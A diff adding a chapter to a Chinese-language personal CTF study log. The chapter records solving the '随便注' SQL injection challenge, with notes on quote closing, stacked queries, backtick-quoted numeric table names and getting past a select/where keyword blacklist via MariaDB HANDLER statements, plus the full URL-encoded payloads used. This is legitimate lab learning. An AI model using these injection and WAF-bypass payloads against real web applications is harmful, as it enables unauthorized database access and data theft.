@@ -937,3 +937,30 @@ x/6gx $rbp-0x20 执行 next 前：
 
 - 12-27 周日：专题①实战——选 1 道没做过的 Web 简单 1 分题，独立走「看源码/抓包 → 找线索 → 构造请求」；验收闭卷讲清 TCP/IP 四层、HTTP 请求/响应结构、信息收集三件套 + 独立解 1 道。
 - 下周主线回到逆向巩固（`Java逆向解密` 等）；周末空余可装 Kali WSL 工具（curl/ffuf/nmap/file/strings/binwalk/tshark）。
+
+## 第二十四章 · Web 系统课专题①实战：字符型注入 → 堆叠注入 → WAF 绕过（2026-12-27，周末横向）
+
+### 24.1 知识点（W07–W10）
+
+- **W07 字符型注入闭合 + 注释**：`inject=1'` → MariaDB 1064 `near ''1'' at line 1`；`1'%23` 闭合引号并用 `#` 注释原句剩余部分。URL 编码：`'`=`%27`、空格=`%20` 或 `+`、`;`=`%3B`、`#`=`%23`、反引号=`%60`。
+- **W08 堆叠注入（stacked injection）**：用 `;` 把原语句与新语句隔开（`show databases` / `show tables` / `show columns from ...` / `handler ...`）；能否执行取决于后端是否使用多语句执行接口（如 `mysqli_multi_query`）；URL 中裸 `;` 可能不送达，要写 `%3B`。
+- **W09 反引号 / 数字表名**：表名全是数字会被 MariaDB 当数字，必须用反引号包成标识符（`` `1919810931114514` ``，URL 写 `%60`）；`show columns from` 查列名与类型（`flag varchar(100)`）。
+- **W10 WAF 黑名单与 handler**：过滤规则 `preg_match("/select|update|delete|drop|insert|where|\./i",$inject)`；`handler` 语句不走 `select`，直接调用存储引擎逐行读表，且 `handler`/`open`/`as`/`read`/`next` 不在黑名单里 → 绕过。`handler \`表名\` open as a;` 建立句柄（别名 `a`），`handler a read next;` 读下一行，`handler a close;` 关闭。
+
+### 24.2 实战记录（12-27，[强网杯 2019] 随便注 / easy_sql，11:18 通过 +1）
+
+- 靶机 `nodrraledkrle2sffchwi5kvme.env.ctf2.wetolink.com`，入口 `/?inject=1`。
+- 流程：`inject=1` → `array(2){ [0]=>"1" [1]=>"hahahah" }`；`inject=1'` → 报 1064 确认字符型注入；`1'%23` 正常。
+- `1'%3Bshow+tables%23` → 表 `1919810931114514`、`words`。
+- `1'%3Bshow+columns+from+%601919810931114514%60%23` → 列 `flag varchar(100)`。
+- 试 `select` 时页面打印 `preg_match("/select|update|delete|drop|insert|where|\./i",$inject)`。
+- 最终 payload：`1'%3Bhandler+%601919810931114514%60+open+as+a%3Bhandler+a+read+next%23` → 读出 flag，提交成功。
+
+### 24.3 复习与卡点
+
+- 闭卷两问：①「分号相当于把上一条闭合了」◐ → `;` 是语句分隔符，闭合引号的是 `'`；后端必须有 `mysqli_multi_query` 这类多语句执行接口。②「handler 因为不走 select」◐ → WAF 黑名单只匹配 `select|update|delete|drop|insert|where|\.`，`handler/open/read/next` 不在其中。
+- 卡点：URL 空格需 `+`/`%20`（`order by2` 会 1064 `near 'by2#'`）；`#` 要 `%23`；`;` 要 `%3B`；数字表名要反引号 `%60`；`select` 被黑名单拦；handler 要先 `open as a` 再 `read next`。
+
+### 24.4 待办
+
+- 12-28 周一起回主线逆向（`Java逆向解密` 等 1 分题）；复习 W07–W10；周末空余装 Kali WSL 工具。
